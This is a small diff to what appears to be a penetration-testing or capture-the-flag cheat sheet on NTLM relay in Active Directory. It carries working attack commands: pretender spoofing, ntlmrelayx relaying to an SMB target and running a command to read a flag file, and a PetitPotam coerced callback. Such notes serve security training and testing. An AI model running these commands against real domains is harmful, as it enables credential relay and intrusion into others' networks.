@@ -314,7 +314,7 @@ pretender -i "vmnet2" --spoof "target1UWhR..." --no-dhcp --no-timestamps
 
 ```ps1
 ntlmrelayx.py -t smb://TARGET.domain.local -smb2support
-ntlmrelayx.py -t smb://TARGET.domain.local -smb2support -c 'type C:\Users\Administrator\Desktop\flag.txt'
+ntlmrelayx.py -t smb://TARGET.domain.local -smb2support -c 'type C:\Users\<USER>\Desktop\flag.txt'
 ```
 
 * Trigger a callback from the server to `[SERVERNAME] + 1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA` using PetitPotam.
